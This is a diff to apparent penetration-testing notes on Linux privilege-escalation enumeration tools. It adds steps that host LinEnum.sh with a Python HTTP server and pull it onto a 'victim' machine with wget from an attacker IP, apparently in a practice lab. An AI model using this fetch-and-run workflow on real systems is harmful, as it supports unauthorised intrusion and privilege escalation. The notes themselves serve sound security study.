@@ -3,7 +3,9 @@
 
 ## LinEnum
 * https://github.com/rebootuser/LinEnum
-* In Victim Linux, `https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh`
+* Script: https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh
+* `python -m SimpleHTTPServer 80`
+* `wget http://10.10.14.14/LinEnum.sh`
 
 ## linuxprivchecker
 * https://github.com/sleventyeleven/linuxprivchecker
